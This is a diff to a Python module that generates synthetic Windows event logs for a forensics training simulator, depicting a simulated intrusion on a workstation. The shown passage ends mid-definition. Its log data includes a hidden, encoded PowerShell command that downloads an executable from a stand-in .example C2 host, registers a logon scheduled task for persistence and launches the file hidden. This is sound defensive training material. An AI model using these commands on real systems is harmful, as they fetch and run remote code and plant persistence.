@@ -1,0 +1,423 @@
+"""Synthetic Windows events for the Event Viewer simulator: helpers that render events the way Windows does, and the
+WS-FIN-07 dataset (CDS Lab Corp, 18 November 2026) used by the Windows Event Logs track.
+
+Everything is invented: the SIDs, GUIDs, process IDs, hashes and names belong to the CDS Lab Corp story
+(app.training.labdata.cds_corp). External addresses are RFC 5737 documentation addresses and every domain ends in
+.example. The PowerShell text in the logs is a plain download of a file from a non-existent .example host; it is shown
+as log content only and is never executed.
+"""
+from __future__ import annotations
+
+import base64
+import hashlib
+import uuid
+
+from app.training.labdata import cds_corp as corp
+from app.training.tracks.items import EventSet, WinEvent, WinLog
+
+DOMAIN = corp.AD_DOMAIN
+FQDN = "WS-FIN-07.cdslab.example"
+LOGS_DIR = r"%SystemRoot%\System32\Winevt\Logs"
+
+SID_SYSTEM = "S-1-5-18"
+SID_NETWORK_SERVICE = "S-1-5-20"
+SID_KARIMOVA = "S-1-5-21-3623811015-3361044348-30300820-1107"
+LOGON_KARIMOVA = "0x3E1A2F4"
+SECURITY = "Microsoft-Windows-Security-Auditing"
+SYSMON = "Microsoft-Windows-Sysmon"
+PS = "Microsoft-Windows-PowerShell"
+SCM = "Service Control Manager"
+
+PS_OPERATIONAL = "Microsoft-Windows-PowerShell/Operational"
+SYSMON_OPERATIONAL = "Microsoft-Windows-Sysmon/Operational"
+TASK_OPERATIONAL = "Microsoft-Windows-TaskScheduler/Operational"
+
+WORD = r"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE"
+OUTLOOK = r"C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE"
+CHROME = r"C:\Program Files\Google\Chrome\Application\chrome.exe"
+POWERSHELL = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+EXPLORER = r"C:\Windows\explorer.exe"
+USERINIT = r"C:\Windows\System32\userinit.exe"
+CONHOST = r"C:\Windows\System32\conhost.exe"
+ATTACHMENT_PATH = (r"C:\Users\a.karimova\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\Q7ZK2M1B"
+                   "\\" + corp.ATTACHMENT["name"])
+
+# The script blocks as PowerShell logs them (4104). Synthetic: the host is a .example name that does not exist.
+DOWNLOAD_SCRIPT = (
+    "$d = Join-Path $env:APPDATA 'UpdSync'\n"
+    "New-Item -ItemType Directory -Path $d -Force | Out-Null\n"
+    f"Invoke-WebRequest -Uri '{corp.DOWNLOAD_URL}' -OutFile (Join-Path $d 'upd_sync.exe') -UseBasicParsing"
+)
+TASK_SCRIPT = (
+    "$a = New-ScheduledTaskAction -Execute (Join-Path $env:APPDATA 'UpdSync\\upd_sync.exe')\n"
+    "$t = New-ScheduledTaskTrigger -AtLogOn -User $env:USERNAME\n"
+    "Register-ScheduledTask -TaskName 'UpdSyncTask' -Action $a -Trigger $t -Force | Out-Null"
+)
+START_SCRIPT = "Start-Process -FilePath (Join-Path $env:APPDATA 'UpdSync\\upd_sync.exe') -WindowStyle Hidden"
+ENCODED = base64.b64encode(DOWNLOAD_SCRIPT.encode("utf-16-le")).decode()
+PS_COMMAND_LINE = f"powershell.exe -NoP -W Hidden -EncodedCommand {ENCODED}"
+
+
+def guid(*parts: object) -> str:
+    return "{" + str(uuid.uuid5(uuid.NAMESPACE_URL, "cdslab/" + "/".join(map(str, parts)))).upper() + "}"
+
+
+def sha256(label: str) -> str:
+    """A stand-in hash for a system binary (computed from a label, so it matches no real file)."""
+    return hashlib.sha256(f"CDS Lab Corp synthetic hash: {label}".encode()).hexdigest().upper()
+
+
+def hexid(n: int) -> str:
+    return hex(n)
+
+
+# ---------------------------------------------------------------- Security log renderers
+
+
+def _subject(sid: str, name: str, domain: str, logon_id: str, title: str = "Subject") -> str:
+    shown = {SID_SYSTEM: "NT AUTHORITY\\SYSTEM", SID_NETWORK_SERVICE: "NT AUTHORITY\\NETWORK SERVICE"}.get(sid, f"{domain}\\{name}")
+    return (f"{title}:\n\tSecurity ID:\t\t{shown}\n\tAccount Name:\t\t{name}\n\tAccount Domain:\t\t{domain}\n"
+            f"\tLogon ID:\t\t{logon_id}")
+
+
+LOGON_TYPE_NAME = {2: "Interactive", 3: "Network", 5: "Service", 7: "Unlock", 10: "RemoteInteractive", 11: "CachedInteractive"}
+
+
+def logon_4624(rid, time, *, user, domain, sid, logon_id, logon_type, process, ip="-", port="-", logon_process="User32",
+               auth="Negotiate", elevated="%%1843", pid=812, tid=1460) -> WinEvent:
+    sys_ = logon_type == 5
+    subject = (SID_SYSTEM, "WS-FIN-07$", DOMAIN, "0x3E7")
+    data = (("SubjectUserSid", subject[0]), ("SubjectUserName", subject[1]), ("SubjectDomainName", subject[2]),
+            ("SubjectLogonId", subject[3]), ("TargetUserSid", sid), ("TargetUserName", user), ("TargetDomainName", domain),
+            ("TargetLogonId", logon_id), ("LogonType", str(logon_type)), ("LogonProcessName", logon_process if not sys_ else "Advapi  "),
+            ("AuthenticationPackageName", auth if not sys_ else "Negotiate"), ("WorkstationName", "WS-FIN-07" if not sys_ else "-"),
+            ("LogonGuid", guid("logon", logon_id) if not sys_ else "{00000000-0000-0000-0000-000000000000}"),
+            ("TransmittedServices", "-"), ("LmPackageName", "-"), ("KeyLength", "0"), ("ProcessId", hexid(pid if sys_ else 0x2E4)),
+            ("ProcessName", process), ("IpAddress", ip), ("IpPort", port), ("ImpersonationLevel", "%%1833"),
+            ("RestrictedAdminMode", "-"), ("TargetOutboundUserName", "-"), ("TargetOutboundDomainName", "-"),
+            ("VirtualAccount", "%%1843"), ("TargetLinkedLogonId", "0x0"), ("ElevatedToken", elevated))
+    who = "NT AUTHORITY\\SYSTEM" if sid == SID_SYSTEM else ("NT AUTHORITY\\NETWORK SERVICE" if sid == SID_NETWORK_SERVICE
+                                                            else f"{domain}\\{user}")
+    msg = ("An account was successfully logged on.\n\n" + _subject(*subject) + "\n\n"
+           f"Logon Information:\n\tLogon Type:\t\t{logon_type}\n\tRestricted Admin Mode:\t-\n\tVirtual Account:\t\tNo\n"
+           f"\tElevated Token:\t\t{'Yes' if elevated == '%%1842' else 'No'}\n\n"
+           "Impersonation Level:\t\tImpersonation\n\n"
+           f"New Logon:\n\tSecurity ID:\t\t{who}\n\tAccount Name:\t\t{user}\n\tAccount Domain:\t\t{domain}\n"
+           f"\tLogon ID:\t\t{logon_id}\n\tLinked Logon ID:\t\t0x0\n\tNetwork Account Name:\t-\n\tNetwork Account Domain:\t-\n"
+           f"\tLogon GUID:\t\t{dict(data)['LogonGuid']}\n\n"
+           f"Process Information:\n\tProcess ID:\t\t{dict(data)['ProcessId']}\n\tProcess Name:\t\t{process}\n\n"
+           f"Network Information:\n\tWorkstation Name:\t{dict(data)['WorkstationName']}\n\tSource Network Address:\t{ip}\n"
+           f"\tSource Port:\t\t{port}\n\n"
+           f"Detailed Authentication Information:\n\tLogon Process:\t\t{dict(data)['LogonProcessName'].strip()}\n"
+           f"\tAuthentication Package:\t{dict(data)['AuthenticationPackageName']}\n\tTransited Services:\t-\n"
+           "\tPackage Name (NTLM only):\t-\n\tKey Length:\t\t0\n\n"
+           "This event is generated when a logon session is created. It is generated on the computer that was accessed.")
+    return WinEvent(rid, time, "Security", SECURITY, 4624, 0, "Logon", msg, data, "Audit Success", pid=pid, tid=tid,
+                    version=2, task_num=12544)
+
+
+def failed_4625(rid, time, *, user, logon_type, status="0xC000006D", sub="0xC000006A", ip="127.0.0.1", port="0") -> WinEvent:
+    data = (("SubjectUserSid", SID_SYSTEM), ("SubjectUserName", "WS-FIN-07$"), ("SubjectDomainName", DOMAIN),
+            ("SubjectLogonId", "0x3E7"), ("TargetUserSid", "S-1-0-0"), ("TargetUserName", user), ("TargetDomainName", DOMAIN),
+            ("Status", status), ("FailureReason", "%%2313"), ("SubStatus", sub), ("LogonType", str(logon_type)),
+            ("LogonProcessName", "User32 "), ("AuthenticationPackageName", "Negotiate"), ("WorkstationName", "WS-FIN-07"),
+            ("TransmittedServices", "-"), ("LmPackageName", "-"), ("KeyLength", "0"), ("ProcessId", "0x2e4"),
+            ("ProcessName", r"C:\Windows\System32\svchost.exe"), ("IpAddress", ip), ("IpPort", port))
+    msg = ("An account failed to log on.\n\n" + _subject(SID_SYSTEM, "WS-FIN-07$", DOMAIN, "0x3E7") + "\n\n"
+           f"Logon Type:\t\t\t{logon_type}\n\n"
+           f"Account For Which Logon Failed:\n\tSecurity ID:\t\tNULL SID\n\tAccount Name:\t\t{user}\n\tAccount Domain:\t\t{DOMAIN}\n\n"
+           f"Failure Information:\n\tFailure Reason:\t\tUnknown user name or bad password.\n\tStatus:\t\t\t{status}\n"
+           f"\tSub Status:\t\t{sub}\n\n"
+           "Process Information:\n\tCaller Process ID:\t0x2e4\n\tCaller Process Name:\tC:\\Windows\\System32\\svchost.exe\n\n"
+           f"Network Information:\n\tWorkstation Name:\tWS-FIN-07\n\tSource Network Address:\t{ip}\n\tSource Port:\t\t{port}\n\n"
+           "Detailed Authentication Information:\n\tLogon Process:\t\tUser32 \n\tAuthentication Package:\tNegotiate\n"
+           "\tTransited Services:\t-\n\tPackage Name (NTLM only):\t-\n\tKey Length:\t\t0\n\n"
+           "This event is generated when a logon request fails. It is generated on the computer where access was attempted.")
+    return WinEvent(rid, time, "Security", SECURITY, 4625, 0, "Logon", msg, data, "Audit Failure", pid=812, tid=1544,
+                    version=0, task_num=12544)
+
+
+def special_4672(rid, time, *, user, sid, logon_id) -> WinEvent:
+    privs = ("SeAssignPrimaryTokenPrivilege\n\t\t\tSeTcbPrivilege\n\t\t\tSeSecurityPrivilege\n\t\t\tSeTakeOwnershipPrivilege\n"
+             "\t\t\tSeLoadDriverPrivilege\n\t\t\tSeBackupPrivilege\n\t\t\tSeRestorePrivilege\n\t\t\tSeDebugPrivilege\n"
+             "\t\t\tSeAuditPrivilege\n\t\t\tSeSystemEnvironmentPrivilege\n\t\t\tSeImpersonatePrivilege\n"
+             "\t\t\tSeDelegateSessionUserImpersonatePrivilege")
+    data = (("SubjectUserSid", sid), ("SubjectUserName", user), ("SubjectDomainName", "NT AUTHORITY"),
+            ("SubjectLogonId", logon_id), ("PrivilegeList", privs))
+    msg = ("Special privileges assigned to new logon.\n\n" + _subject(sid, user, "NT AUTHORITY", logon_id) +
+           f"\n\nPrivileges:\t\t{privs}")
+    return WinEvent(rid, time, "Security", SECURITY, 4672, 0, "Special Logon", msg, data, "Audit Success", pid=812,
+                    tid=1460, task_num=12548)
+
+
+def process_4688(rid, time, *, image, pid, parent, ppid, user="a.karimova", sid=SID_KARIMOVA, logon_id=LOGON_KARIMOVA,
+                 command_line="", elevation="%%1938", label="S-1-16-8192") -> WinEvent:
+    elevation_text = {"%%1936": "TokenElevationTypeDefault (1)", "%%1937": "TokenElevationTypeFull (2)",
+                      "%%1938": "TokenElevationTypeLimited (3)"}[elevation]
+    label_text = {"S-1-16-8192": "Mandatory Label\\Medium Mandatory Level", "S-1-16-12288": "Mandatory Label\\High Mandatory Level",
+                  "S-1-16-16384": "Mandatory Label\\System Mandatory Level"}[label]
+    data = (("SubjectUserSid", sid), ("SubjectUserName", user), ("SubjectDomainName", DOMAIN), ("SubjectLogonId", logon_id),
+            ("NewProcessId", hexid(pid)), ("NewProcessName", image), ("TokenElevationType", elevation),
+            ("ProcessId", hexid(ppid)), ("CommandLine", command_line), ("TargetUserSid", "S-1-0-0"), ("TargetUserName", "-"),
+            ("TargetDomainName", "-"), ("TargetLogonId", "0x0"), ("ParentProcessName", parent), ("MandatoryLabel", label))
+    msg = ("A new process has been created.\n\n" + _subject(sid, user, DOMAIN, logon_id, "Creator Subject") + "\n\n"
+           "Target Subject:\n\tSecurity ID:\t\tNULL SID\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\n"
+           f"Process Information:\n\tNew Process ID:\t\t{hexid(pid)}\n\tNew Process Name:\t{image}\n"
+           f"\tToken Elevation Type:\t{elevation_text}\n\tMandatory Label:\t\t{label_text}\n"
+           f"\tCreator Process ID:\t{hexid(ppid)}\n\tCreator Process Name:\t{parent}\n\tProcess Command Line:\t{command_line}\n\n"
+           "Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User "
+           "Account Control policy.")
+    return WinEvent(rid, time, "Security", SECURITY, 4688, 0, "Process Creation", msg, data, "Audit Success", pid=4,
+                    tid=7720, version=2, task_num=13312)
+
+
+def task_4698(rid, time, *, name, command, user="a.karimova", sid=SID_KARIMOVA, logon_id=LOGON_KARIMOVA) -> WinEvent:
+    content = ('<?xml version="1.0" encoding="UTF-16"?>\n'
+               '<Task version="1.4" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">\n'
+               f'  <RegistrationInfo><URI>{name}</URI></RegistrationInfo>\n'
+               f'  <Triggers><LogonTrigger><Enabled>true</Enabled><UserId>{DOMAIN}\\{user}</UserId></LogonTrigger></Triggers>\n'
+               f'  <Principals><Principal id="Author"><UserId>{sid}</UserId><LogonType>InteractiveToken</LogonType></Principal></Principals>\n'
+               f'  <Actions Context="Author"><Exec><Command>{command}</Command></Exec></Actions>\n'
+               '</Task>')
+    data = (("SubjectUserSid", sid), ("SubjectUserName", user), ("SubjectDomainName", DOMAIN), ("SubjectLogonId", logon_id),
+            ("TaskName", name), ("TaskContent", content), ("ClientProcessStartKey", "4503599627370561"),
+            ("ClientProcessId", "7996"), ("ParentProcessId", "6688"), ("RpcCallClientLocality", "0"), ("FQDN", FQDN))
+    msg = ("A scheduled task was created.\n\n" + _subject(sid, user, DOMAIN, logon_id) + "\n\n"
+           f"Task Information:\n\tTask Name: \t\t{name}\n\tTask Content: \t\t{content}\n\n"
+           "Other Information:\n\tProcessCreationTime: \t\t4503599627370561\n\tClientProcessId: \t\t\t7996\n"
+           "\tParentProcessId: \t\t\t6688\n\tFQDN: \t\t0")
+    return WinEvent(rid, time, "Security", SECURITY, 4698, 0, "Other Object Access Events", msg, data, "Audit Success",
+                    pid=1284, tid=5520, version=1, task_num=12804)
+
+
+# ---------------------------------------------------------------- Sysmon renderers (Sysmon writes "Name: value" lines)
+
+
+SYSMON_TASK = {1: ("Process Create (rule: ProcessCreate)", "Process Create"),
+               3: ("Network connection detected (rule: NetworkConnect)", "Network connection detected"),
+               11: ("File created (rule: FileCreate)", "File created"),
+               22: ("Dns query (rule: DnsQuery)", "Dns query")}
+
+
+def sysmon(rid, time, eid, fields: tuple[tuple[str, str], ...], version=5) -> WinEvent:
+    task, title = SYSMON_TASK[eid]
+    msg = f"{title}:\n" + "\n".join(f"{k}: {v}" for k, v in fields)
+    return WinEvent(rid, time, SYSMON_OPERATIONAL, SYSMON, eid, 4, task, msg, fields, "0x8000000000000000",
+                    user="NT AUTHORITY\\SYSTEM", sid=SID_SYSTEM, pid=2788, tid=3420, version=version, task_num=eid)
+
+
+def sysmon_process(rid, time, *, image, pid, cmd, parent, ppid, parent_cmd, desc, product="Microsoft® Windows® Operating System",
+                   company="Microsoft Corporation", original, version_text, cwd=r"C:\Users\a.karimova\Documents\\",
+                   user=f"{DOMAIN}\\a.karimova", integrity="Medium") -> WinEvent:
+    utc = time.replace("T", " ").rstrip("Z")
+    return sysmon(rid, time, 1, (
+        ("RuleName", "-"), ("UtcTime", utc), ("ProcessGuid", guid("proc", pid)), ("ProcessId", str(pid)), ("Image", image),
+        ("FileVersion", version_text), ("Description", desc), ("Product", product), ("Company", company),
+        ("OriginalFileName", original), ("CommandLine", cmd), ("CurrentDirectory", cwd.replace("\\\\", "\\")),
+        ("User", user), ("LogonGuid", guid("logon", LOGON_KARIMOVA)), ("LogonId", LOGON_KARIMOVA), ("TerminalSessionId", "1"),
+        ("IntegrityLevel", integrity), ("Hashes", f"SHA256={sha256(image)}"), ("ParentProcessGuid", guid("proc", ppid)),
+        ("ParentProcessId", str(ppid)), ("ParentImage", parent), ("ParentCommandLine", parent_cmd),
+        ("ParentUser", user)))
+
+
+def sysmon_network(rid, time, *, image, pid, proto, src_port, dst_ip, dst_port, dst_host="-") -> WinEvent:
+    utc = time.replace("T", " ").rstrip("Z")
+    return sysmon(rid, time, 3, (
+        ("RuleName", "-"), ("UtcTime", utc), ("ProcessGuid", guid("proc", pid)), ("ProcessId", str(pid)), ("Image", image),
+        ("User", f"{DOMAIN}\\a.karimova"), ("Protocol", proto), ("Initiated", "true"), ("SourceIsIpv6", "false"),
+        ("SourceIp", "10.20.30.47"), ("SourceHostname", FQDN), ("SourcePort", str(src_port)), ("SourcePortName", "-"),
+        ("DestinationIsIpv6", "false"), ("DestinationIp", dst_ip), ("DestinationHostname", dst_host),
+        ("DestinationPort", str(dst_port)), ("DestinationPortName", {80: "http", 443: "https"}.get(dst_port, "-"))))
+
+
+# ---------------------------------------------------------------- System / Application / PowerShell renderers
+
+
+def system(rid, time, provider, eid, level, task, message, data=(), *, user="N/A", sid="", pid=4, tid=0, keywords="Classic") -> WinEvent:
+    return WinEvent(rid, time, "System", provider, eid, level, task, message, tuple(data), keywords, user, sid, pid, tid)
+
+
+def service_state(rid, time, name, state) -> WinEvent:
+    return system(rid, time, SCM, 7036, 4, "None", f"The {name} service entered the {state} state.",
+                  (("param1", name), ("param2", state)), pid=812, tid=900)
+
+
+def application(rid, time, provider, eid, level, task, message, data=(), *, user="N/A", sid="") -> WinEvent:
+    return WinEvent(rid, time, "Application", provider, eid, level, task, message, tuple(data), "Classic", user, sid, 0, 0)
+
+
+def script_block(rid, time, text, *, path="", level=3, user=f"{DOMAIN}\\a.karimova", sid=SID_KARIMOVA, pid=7996) -> WinEvent:
+    sb_id = guid("scriptblock", rid)
+    msg = f"Creating Scriptblock text (1 of 1):\n{text}\n\nScriptBlock ID: {sb_id[1:-1].lower()}\nPath: {path}"
+    data = (("MessageNumber", "1"), ("MessageTotal", "1"), ("ScriptBlockText", text), ("ScriptBlockId", sb_id[1:-1].lower()),
+            ("Path", path))
+    return WinEvent(rid, time, PS_OPERATIONAL, PS, 4104, level, "Execute a Remote Command", msg, data, "0x0", user, sid,
+                    pid, 6120, 1, 2, "On create calls")
+
+
+def ps_console(rid, time, eid, *, user=f"{DOMAIN}\\a.karimova", sid=SID_KARIMOVA, pid=7996) -> WinEvent:
+    text = {40961: "PowerShell console is starting up", 40962: "PowerShell console is ready for user input"}[eid]
+    return WinEvent(rid, time, PS_OPERATIONAL, PS, eid, 4, "PowerShell Console Startup", text, (), "0x0", user, sid, pid,
+                    6120, 1, 4, {40961: "Start", 40962: "Stop"}[eid])
+
+
+# ---------------------------------------------------------------- WS-FIN-07, 18 November 2026 (UTC; host clock UTC+04:00)
+
+_D = "2026-11-18T"
+UPD = corp.PAYLOAD["path"]
+
+_SECURITY_EVENTS = (
+    WinEvent(52090, _D + "08:29:59.104Z", "Security", "Microsoft-Windows-Eventlog", 1100, 4, "Service shutdown",
+             "The event logging service has shut down.", (), "Audit Success", pid=1360, tid=2280, task_num=103),
+    WinEvent(52091, _D + "08:31:01.220Z", "Security", SECURITY, 4608, 0, "Security State Change",
+             "Windows is starting up.\n\nThis event is logged when LSASS.EXE starts and the auditing subsystem is initialized.",
+             (), "Audit Success", pid=812, tid=836, task_num=12288),
+    logon_4624(52092, _D + "08:31:03.015Z", user="SYSTEM", domain="NT AUTHORITY", sid=SID_SYSTEM, logon_id="0x3E7",
+               logon_type=5, process=r"C:\Windows\System32\services.exe", elevated="%%1842", pid=0x2c4),
+    special_4672(52093, _D + "08:31:03.015Z", user="SYSTEM", sid=SID_SYSTEM, logon_id="0x3E7"),
+    logon_4624(52094, _D + "08:31:04.770Z", user="NETWORK SERVICE", domain="NT AUTHORITY", sid=SID_NETWORK_SERVICE,
+               logon_id="0x3E4", logon_type=5, process=r"C:\Windows\System32\services.exe", elevated="%%1842", pid=0x2c4),
+    special_4672(52095, _D + "08:31:04.771Z", user="NETWORK SERVICE", sid=SID_NETWORK_SERVICE, logon_id="0x3E4"),
+    failed_4625(52096, _D + "08:37:40.402Z", user="a.karimova", logon_type=2),
+    failed_4625(52097, _D + "08:37:52.118Z", user="a.karimova", logon_type=2),
+    logon_4624(52098, _D + "08:38:05.630Z", user="a.karimova", domain=DOMAIN, sid=SID_KARIMOVA, logon_id=LOGON_KARIMOVA,
+               logon_type=2, process=r"C:\Windows\System32\svchost.exe", ip="127.0.0.1", port="0", auth="Negotiate"),
+    process_4688(52099, _D + "08:38:06.902Z", image=EXPLORER, pid=3896, parent=USERINIT, ppid=3712),
+    process_4688(52100, _D + "08:41:15.330Z", image=OUTLOOK, pid=4410, parent=EXPLORER, ppid=3896),
+    process_4688(52101, _D + "08:44:02.511Z", image=CHROME, pid=9120, parent=EXPLORER, ppid=3896),
+    process_4688(52102, _D + "08:50:48.774Z", image=WORD, pid=6688, parent=OUTLOOK, ppid=4410),
+    process_4688(52103, _D + "08:51:02.148Z", image=POWERSHELL, pid=7996, parent=WORD, ppid=6688),
+    process_4688(52104, _D + "08:51:02.301Z", image=CONHOST, pid=8012, parent=POWERSHELL, ppid=7996),
+    task_4698(52105, _D + "08:53:40.522Z", name=corp.SCHEDULED_TASK, command=r"%APPDATA%\UpdSync\upd_sync.exe"),
+    process_4688(52106, _D + "08:54:58.761Z", image=UPD, pid=5212, parent=POWERSHELL, ppid=7996),
+    failed_4625(52107, _D + "08:59:14.880Z", user="a.karimova", logon_type=7),
+    logon_4624(52108, _D + "08:59:21.003Z", user="a.karimova", domain=DOMAIN, sid=SID_KARIMOVA, logon_id="0x3F0B9C1",
+               logon_type=7, process=r"C:\Windows\System32\svchost.exe", ip="127.0.0.1", port="0"),
+)
+
+_SYSTEM_EVENTS = (
+    system(18820, _D + "08:29:40.118Z", "User32", 1074, 4, "None",
+           "The process C:\\Windows\\System32\\svchost.exe (WS-FIN-07) has initiated the restart of computer WS-FIN-07 on "
+           "behalf of user NT AUTHORITY\\SYSTEM for the following reason: Operating System: Service pack (Planned)\n"
+           " Reason Code: 0x80020010\n Shutdown Type: restart\n Comment: ",
+           (("param1", r"C:\Windows\System32\svchost.exe (WS-FIN-07)"), ("param2", "WS-FIN-07"),
+            ("param3", "Operating System: Service pack (Planned)"), ("param4", "0x80020010"), ("param5", "restart"),
+            ("param6", ""), ("param7", "NT AUTHORITY\\SYSTEM")), user="NT AUTHORITY\\SYSTEM", sid=SID_SYSTEM, pid=1844),
+    system(18821, _D + "08:29:58.560Z", "EventLog", 6006, 4, "None", "The Event log service was stopped."),
+    system(18822, _D + "08:31:02.004Z", "EventLog", 6009, 4, "None",
+           "Microsoft (R) Windows (R) 10.00. 22631  Multiprocessor Free.",
+           (("param1", "10.00."), ("param2", "22631"), ("param3", ""), ("param4", "Multiprocessor Free"), ("param5", "3880"))),
+    system(18823, _D + "08:31:02.004Z", "EventLog", 6005, 4, "None", "The Event log service was started."),
+    service_state(18824, _D + "08:31:08.410Z", "Windows Update", "running"),
+    service_state(18825, _D + "08:31:09.022Z", "Print Spooler", "running"),
+    system(18826, _D + "08:31:12.330Z", SCM, 7000, 2, "None",
+           "The CDS PrintAgent service failed to start due to the following error: \nThe system cannot find the file specified.",
+           (("param1", "CDS PrintAgent"), ("param2", "%%2")), pid=812, tid=900),
+    system(18827, _D + "08:31:30.000Z", "EventLog", 6013, 4, "None", "The system uptime is 31 seconds.",
+           (("param1", "31"), ("param2", "60"), ("param3", "0"), ("param4", "0"), ("param5", "240"),
+            ("param6", "Azerbaijan Standard Time"))),
+    system(18828, _D + "08:31:40.551Z", "Microsoft-Windows-Time-Service", 35, 4, "None",
+           "The time service is now synchronizing the system time with the time source DC-01.cdslab.example "
+           "(ntp.d|10.20.30.47:123->10.20.10.10:123) with reference id 168432650. Current local stratum number is 4.",
+           (("TimeSource", "DC-01.cdslab.example (ntp.d|10.20.30.47:123->10.20.10.10:123)"), ("ReferenceId", "168432650"),
+            ("CurrentStratumNumber", "4")), user="LOCAL SERVICE", sid="S-1-5-19", pid=1772),
+    system(18829, _D + "08:31:44.719Z", "Microsoft-Windows-DNS-Client", 1014, 3, "(1014)",
+           "Name resolution for the name wpad.cdslab.example timed out after none of the configured DNS servers responded.",
+           (("QueryName", "wpad.cdslab.example"), ("AddressLength", "128"), ("Address", "10.20.10.10")),
+           user="NETWORK SERVICE", sid=SID_NETWORK_SERVICE, pid=1636),
+    system(18830, _D + "08:32:05.890Z", SCM, 7040, 4, "None",
+           "The start type of the Background Intelligent Transfer Service service was changed from demand start to auto start.",
+           (("param1", "Background Intelligent Transfer Service"), ("param2", "demand start"), ("param3", "auto start"),
+            ("param4", "BITS")), user="NT AUTHORITY\\SYSTEM", sid=SID_SYSTEM, pid=812, tid=900),
+    service_state(18831, _D + "08:46:20.440Z", "WinHTTP Web Proxy Auto-Discovery Service", "running"),
+    service_state(18832, _D + "08:58:03.112Z", "WinHTTP Web Proxy Auto-Discovery Service", "stopped"),
+)
+
+_APPLICATION_EVENTS = (
+    application(9410, _D + "08:31:20.004Z", "Microsoft-Windows-Security-SPP", 16384, 4, "None",
+                "Successfully scheduled Software Protection service for re-start at 2026-11-19T08:31:20Z. Reason: RulesEngine.",
+                (("param1", "2026-11-19T08:31:20Z"), ("param2", "RulesEngine"))),
+    application(9411, _D + "08:44:30.218Z", "Application Error", 1000, 2, "Application Crashing Events",
+                "Faulting application name: CDSPrintAgentUI.exe, version: 2.4.1.0, time stamp: 0x6512a0c4\n"
+                "Faulting module name: CDSPrintAgentUI.exe, version: 2.4.1.0, time stamp: 0x6512a0c4\n"
+                "Exception code: 0xc0000005\nFault offset: 0x0000000000014a2c\nFaulting process id: 0x0x2310\n"
+                "Faulting application path: C:\\Program Files\\CDS\\PrintAgent\\CDSPrintAgentUI.exe",
+                (("AppName", "CDSPrintAgentUI.exe"), ("AppVersion", "2.4.1.0"), ("ExceptionCode", "c0000005"),
+                 ("FaultingOffset", "0000000000014a2c"), ("AppPath", r"C:\Program Files\CDS\PrintAgent\CDSPrintAgentUI.exe"))),
+    application(9412, _D + "08:44:31.002Z", "Windows Error Reporting", 1001, 4, "None",
+                "Fault bucket , type 0\nEvent Name: APPCRASH\nResponse: Not available\n\nProblem signature:\n"
+                "P1: CDSPrintAgentUI.exe\nP2: 2.4.1.0\nP7: c0000005\n\nThese files may be available here:\n"
+                "C:\\ProgramData\\Microsoft\\Windows\\WER\\ReportArchive\\AppCrash_CDSPrintAgentUI_7c1f",
+                (("EventType", "APPCRASH"), ("P1", "CDSPrintAgentUI.exe"), ("P2", "2.4.1.0"))),
+)
+
+_PS_EVENTS = (
+    ps_console(3301, _D + "08:35:12.002Z", 40961, user="NT AUTHORITY\\SYSTEM", sid=SID_SYSTEM, pid=2016),
+    ps_console(3302, _D + "08:35:12.410Z", 40962, user="NT AUTHORITY\\SYSTEM", sid=SID_SYSTEM, pid=2016),
+    script_block(3303, _D + "08:35:12.880Z", "Get-Service -Name Spooler | Select-Object Name, Status",
+                 path=r"C:\ProgramData\CDS\IT\check-spooler.ps1", level=5, user="NT AUTHORITY\\SYSTEM", sid=SID_SYSTEM, pid=2016),
+    ps_console(3304, _D + "08:51:02.880Z", 40961),
+    ps_console(3305, _D + "08:51:03.104Z", 40962),
+    script_block(3306, _D + "08:51:05.220Z", DOWNLOAD_SCRIPT),
+    script_block(3307, _D + "08:53:39.900Z", TASK_SCRIPT),
+    script_block(3308, _D + "08:54:58.100Z", START_SCRIPT),
+)
+
+_SYSMON_EVENTS = (
+    sysmon_process(7720, _D + "08:41:15.340Z", image=OUTLOOK, pid=4410, cmd=f'"{OUTLOOK}" ', parent=EXPLORER, ppid=3896,
+                   parent_cmd=EXPLORER, desc="Microsoft Outlook", product="Microsoft Outlook", original="Outlook.exe",
+                   version_text="16.0.17928.20156"),
+    sysmon_process(7721, _D + "08:44:02.520Z", image=CHROME, pid=9120, cmd=f'"{CHROME}" ', parent=EXPLORER, ppid=3896,
+                   parent_cmd=EXPLORER, desc="Google Chrome", product="Google Chrome", company="Google LLC",
+                   original="chrome.exe", version_text="131.0.6778.86"),
+    sysmon_process(7722, _D + "08:50:48.785Z", image=WORD, pid=6688,
+                   cmd=f'"{WORD}" /n "{ATTACHMENT_PATH}" /o ""', parent=OUTLOOK, ppid=4410, parent_cmd=f'"{OUTLOOK}" ',
+                   desc="Microsoft Word", product="Microsoft Office", original="WinWord.exe", version_text="16.0.17928.20156"),
+    sysmon_process(7723, _D + "08:51:02.152Z", image=POWERSHELL, pid=7996, cmd=PS_COMMAND_LINE, parent=WORD, ppid=6688,
+                   parent_cmd=f'"{WORD}" /n "{ATTACHMENT_PATH}" /o ""', desc="Windows PowerShell", original="PowerShell.EXE",
+                   version_text="10.0.22621.3880 (WinBuild.160101.0800)"),
+    sysmon(7724, _D + "08:51:05.912Z", 22, (
+        ("RuleName", "-"), ("UtcTime", "2026-11-18 08:51:05.905"), ("ProcessGuid", guid("proc", 7996)), ("ProcessId", "7996"),
+        ("QueryName", corp.C2_DOMAIN), ("QueryStatus", "0"), ("QueryResults", f"::ffff:{corp.C2_IP};"), ("Image", POWERSHELL),
+        ("User", f"{DOMAIN}\\a.karimova"))),
+    sysmon_network(7725, _D + "08:51:06.040Z", image=POWERSHELL, pid=7996, proto="tcp", src_port=50122, dst_ip=corp.C2_IP,
+                   dst_port=80, dst_host=corp.C2_DOMAIN),
+    sysmon(7726, _D + "08:51:09.318Z", 11, (
+        ("RuleName", "-"), ("UtcTime", "2026-11-18 08:51:09.311"), ("ProcessGuid", guid("proc", 7996)), ("ProcessId", "7996"),
+        ("Image", POWERSHELL), ("TargetFilename", UPD), ("CreationUtcTime", "2026-11-18 08:51:09.311"),
+        ("User", f"{DOMAIN}\\a.karimova"))),
+    sysmon_process(7727, _D + "08:54:58.770Z", image=UPD, pid=5212, cmd=f'"{UPD}" ', parent=POWERSHELL, ppid=7996,
+                   parent_cmd=PS_COMMAND_LINE, desc="-", product="-", company="-", original="-", version_text="-",
